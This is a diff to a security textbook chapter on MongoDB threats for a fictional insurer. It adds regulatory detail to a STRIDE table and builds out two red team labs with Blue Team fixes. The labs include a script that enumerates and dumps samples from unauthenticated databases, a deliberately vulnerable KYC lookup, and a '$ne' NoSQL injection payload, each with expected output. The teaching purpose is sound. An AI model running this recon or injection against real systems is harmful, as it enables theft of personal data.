@@ -4,12 +4,12 @@
 
 | Threat Category | Specific Vector in Woodgrove Context | Business & Regulatory Impact | Technical Mitigation |
 | :--- | :--- | :--- | :--- |
-| **Spoofing** | Microservice impersonation over unencrypted TCP. | Theft of customer identity records; regulatory fines under GDPR. | Mutual TLS (mTLS) with client certificates; X.509 Auth (Ch. 3, 4). |
-| **Tampering** | Rogue DBA modifying SEPA IBANs directly in storage files. | Financial loss via fraudulent pension payouts; loss of audit integrity. | Client-Side Field Level Encryption (CSFLE); Change Stream alerting (Ch. 6, 14). |
-| **Repudiation** | Unauthenticated administrative changes executed without logging. | Inability to satisfy regulatory compliance mandates or prove breach source. | Targeted Audit Logging to WORM storage; syslog integration (Ch. 13). |
-| **Information Disclosure** | Memory dump or storage snapshot exfiltration containing PHI. | Massive data exposure; notification mandates under GDPR Art. 33. | WiredTiger Encryption at Rest; Queryable Encryption (Ch. 3, 7). |
-| **Denial of Service** | Unindexed regex queries on high-cardinality identity collections. | Outage of front-end KYC and claims management portals. | Index discipline; granular RBAC restricting full collection scans (Ch. 5, 12). |
-| **Elevation of Privilege** | Exploiting overly permissive default roles (`readWriteAnyDatabase`). | Complete cluster compromise; unauthorized access to all business units. | Custom granular RBAC roles; Least Privilege enforcement (Ch. 5). |
+| **Spoofing** | Microservice impersonation over unencrypted TCP. | Theft of customer identity records; breach of GDPR Art. 32(1)(b) (fines up to 2% / €10M under Art. 83(4)); PCI DSS 8.x findings. | Mutual TLS (mTLS) with client certificates; X.509 Auth (Ch. 3, 4). |
+| **Tampering** | Rogue DBA modifying SEPA IBANs directly in storage files. | Fraudulent pension payouts; unauthorised SDD collections refundable for 13 months (PSD2 Arts. 71, 73); integrity breach under GDPR Art. 5(1)(f). | Client-Side Field Level Encryption (CSFLE); Change Stream alerting (Ch. 6, 14). |
+| **Repudiation** | Unauthenticated administrative changes executed without logging. | Cannot demonstrate compliance (GDPR Art. 5(2)) or document the breach (Art. 33(5)); fails PCI DSS 10.2 and 10.3. | Targeted Audit Logging to WORM storage; syslog integration (Ch. 13). |
+| **Information Disclosure** | Memory dump or storage snapshot exfiltration containing PHI. | 72-hour notification to the authority (GDPR Art. 33) and letters to every data subject (Art. 34) unless data was unintelligible (Art. 34(3)(a)); fines up to 4% / €20M (Art. 83(5)) for Art. 9 data. | WiredTiger Encryption at Rest; Queryable Encryption (Ch. 3, 7). |
+| **Denial of Service** | Unindexed regex queries on high-cardinality identity collections. | Outage of KYC and claims portals; loss of availability under GDPR Art. 32(1)(b)-(c); major ICT incident reporting under DORA. | Index discipline; granular RBAC restricting full collection scans (Ch. 5, 12). |
+| **Elevation of Privilege** | Exploiting overly permissive default roles (`readWriteAnyDatabase`). | Complete cluster compromise; violation of need-to-know (PCI DSS 7.2) and data protection by design (GDPR Art. 25). | Custom granular RBAC roles; Least Privilege enforcement (Ch. 5). |
 
 ## The Four Threat Actors {#sec-ch02-actors}
 
@@ -32,21 +32,33 @@ In cloud environments, threat actors exploit exposed management interfaces, over
 
 ## Red Team Lab 1: Reconnaissance and Exfiltration {#sec-ch02-lab1}
 
+> **Scope:** Attacker's foothold: any machine on the same network segment, with Python and PyMongo installed. No credentials needed.
+>
+> **Gap exposed:** Demonstrates the missing network restriction and authentication. An open `bindIp` plus disabled authorization turns one compromised host into full database access.
+
 `redteam_exfil.py`:
 
 ```python
+# Red Team reconnaissance against the zero-security baseline of Chapter 1.
+# The script needs no credentials: on an instance without authorization,
+# any client that can reach TCP 27017 can enumerate and read every database.
 from pymongo import MongoClient
 
 def execute_recon():
-    # Connecting to unauthenticated default instance
+    # serverSelectionTimeoutMS=2000 makes the scan fail fast if the port is closed.
     client = MongoClient("mongodb://localhost:27017/", serverSelectionTimeoutMS=2000)
+
+    # listDatabases succeeds without authentication on the baseline instance.
     dbs = client.list_database_names()
     print(f"[+] Discovered Databases: {dbs}")
 
     for db_name in dbs:
+        # Skip internal system databases; they hold no business data.
         if db_name in ["admin", "config", "local"]:
             continue
         db = client[db_name]
+        # For every collection, pull one document to prove read access and to
+        # learn the schema (field names alone reveal what the data is).
         for coll_name in db.list_collection_names():
             sample = db[coll_name].find_one()
             print(f"[!] Exfiltrated sample from {db_name}.{coll_name}: {sample}")
@@ -55,35 +67,117 @@ if __name__ == "__main__":
     execute_recon()
 ```
 
+Expected output (abridged; values vary):
+
+```text
+[+] Discovered Databases: ['admin', 'config', 'local', 'woodgrove_insurance']
+[!] Exfiltrated sample from woodgrove_insurance.customers: {'_id': '0b6f0c1e-...', 'tax_id': '512-38-0921', 'first_name': 'Laura', 'last_name': 'Mills', 'email': 'lmills@example.org', 'phone': '(555) 013-2210', 'annual_income': 84211.57}
+[!] Exfiltrated sample from woodgrove_insurance.health_profiles: {'_id': '6d2a...', 'customer_id': '0b6f0c1e-...', 'smoker': True, 'bmi': 27.4, 'conditions': [{'icd10_code': 'I10', 'diagnosed_date': '2021-05-10', 'severity': 'MODERATE'}]}
+[!] Exfiltrated sample from woodgrove_insurance.payment_methods: {'_id': '91c4...', 'customer_id': '0b6f0c1e-...', 'iban': 'GB82WEST12345698765432', 'bic': 'WESTGB2L', 'bank_name': 'Acme Ltd'}
+[!] Exfiltrated sample from woodgrove_insurance.contracts: {'_id': 'f3e1...', 'customer_id': '0b6f0c1e-...', 'policy_type': 'PENSION', 'coverage_amount': 412093.11, 'monthly_premium': 233.9}
+```
+
+::: {.callout-caution title="In the News: When Open Databases Meet Automated Attackers"}
+- **The 2017 MongoDB ransom wave.** Between December 2016 and January 2017, attackers scanned the internet for MongoDB servers that accepted connections without authentication, copied the data, deleted it, and left a ransom note demanding Bitcoin. KrebsOnSecurity reported that at least 29,000 databases had been erased, and that victims who paid rarely got their data back ([KrebsOnSecurity, January 2017](https://krebsonsecurity.com/2017/01/extortionists-wipe-thousands-of-databases-victims-who-pay-up-get-stiffed/)).
+- **Verifications.io (2019).** An email-validation company left a 150 GB MongoDB instance online without authentication. Researchers found more than 800 million records, some including dates of birth, phone numbers and mortgage details, and the company took itself offline ([SecurityWeek](https://www.securityweek.com/unprotected-mongodb-instance-exposes-800-million-emails/)).
+
+Both incidents need nothing more sophisticated than `redteam_exfil.py`. The countermeasures (network binding, mandatory TLS and authentication) start in @sec-ch03.
+:::
+
 ## Red Team Lab 2: NoSQL Injection on KYC Lookup {#sec-ch02-lab2}
+
+> **Scope:** Back-end KYC API (Python), executed on every customer lookup request.
+>
+> **Gap exposed:** Shows how passing request JSON straight into a filter lets the caller inject query operators and read every customer record.
 
 Vulnerable back-end endpoint implementation:
 
 ```python
 # VULNERABLE CODE - DO NOT USE IN PRODUCTION
 def kyc_lookup_vulnerable(user_input_tax_id):
-    # Attacker passes: {"$ne": ""}
+    # The value comes straight from a JSON request body. If the attacker sends
+    #   {"tax_id": {"$ne": ""}}
+    # the variable is a dict, not a string, and the resulting filter becomes
+    #   {"tax_id": {"$ne": ""}}  -> "tax_id is not empty" -> matches EVERY customer.
     query = {"tax_id": user_input_tax_id}
     return db.customers.find(query)
 ```
 
+> **Scope:** `mongosh` on the lab VM, run by the Red Team to show what the vulnerable endpoint effectively sends to the server.
+>
+> **Gap exposed:** Makes the injection visible: one operator turns a single-record lookup into a full-collection match.
+
+The injection from `mongosh`, showing what the server receives:
+
+```javascript
+use woodgrove_insurance;
+
+// Legitimate lookup: exactly one match.
+db.customers.countDocuments({ tax_id: "512-38-0921" });
+
+// Injected operator: every document with a non-empty tax_id matches.
+db.customers.countDocuments({ tax_id: { $ne: "" } });
+```
+
+Expected output:
+
+```text
+switched to db woodgrove_insurance
+1
+100000
+```
+
 **Blue Team Remediation (Pydantic v2 Defense):**
+
+> **Scope:** Same KYC API process, placed in front of every handler that builds a MongoDB filter from user input.
+>
+> **Gap addressed:** Closes NoSQL injection at the application boundary, before the query reaches the driver. Type enforcement rejects objects, and an allow-list regex rejects malformed strings.
 
 ```python
 from pydantic import BaseModel, Field, field_validator
 import re
 
+# Accepted format: 9-16 upper-case letters, digits or hyphens. This covers the
+# US SSN format generated by the seed script (123-45-6789) and the alphanumeric
+# tax IDs used in later chapters (TX123456789).
+TAX_ID_PATTERN = re.compile(r"[A-Z0-9-]{9,16}")
+
 class CustomerLookupRequest(BaseModel):
+    # Declaring the field as `str` is the first line of defense: Pydantic
+    # refuses a dict such as {"$ne": ""} with a "string_type" validation error
+    # before any custom validator runs, so no query operator can reach PyMongo.
     tax_id: str = Field(...)
 
     @field_validator("tax_id")
     @classmethod
     def validate_tax_id(cls, v: str) -> str:
-        # Strict alphanumeric regex enforcement prevents operator injection
-        if not re.match(r"^[A-Z0-9]{9,16}$", v):
+        # Second line of defense: an allow-list regex. fullmatch() anchors the
+        # pattern at both ends, so values like "123-45-6789$where" are rejected.
+        if not TAX_ID_PATTERN.fullmatch(v):
             raise ValueError("Invalid Tax ID format.")
         return v
+
+# Usage at the API boundary:
+#   req = CustomerLookupRequest.model_validate(request_json)
+#   db.customers.find({"tax_id": req.tax_id})
+if __name__ == "__main__":
+    print(CustomerLookupRequest(tax_id="512-38-0921"))
+    try:
+        CustomerLookupRequest(tax_id={"$ne": ""})
+    except Exception as e:
+        print(f"[+] Injection blocked: {e.errors()[0]['type']}")
 ```
+
+Expected output:
+
+```text
+tax_id='512-38-0921'
+[+] Injection blocked: string_type
+```
+
+::: {.callout-caution title="In the News: NoSQL Injection in Rocket.Chat (CVE-2021-22911)"}
+In 2021, SonarSource researchers disclosed two NoSQL injection flaws in the Rocket.Chat team-messaging platform, which uses MongoDB. The root cause was the one shown above: request parameters were passed into MongoDB queries without type checks. One flaw let an unauthenticated attacker leak a user's password-reset token through a blind injection. Chained together, the flaws allowed takeover of an administrator account and, through an admin webhook feature, command execution on the server. NVD rates it CVSS 9.8 (Critical). The fix was the same as this chapter's remediation: strict type checks and tighter input restrictions ([SonarSource](https://www.sonarsource.com/blog/nosql-injections-in-rocket-chat/), [NVD](https://nvd.nist.gov/vuln/detail/cve-2021-22911)).
+:::
 
 ## Mitigation Roadmap {#sec-ch02-roadmap}
 
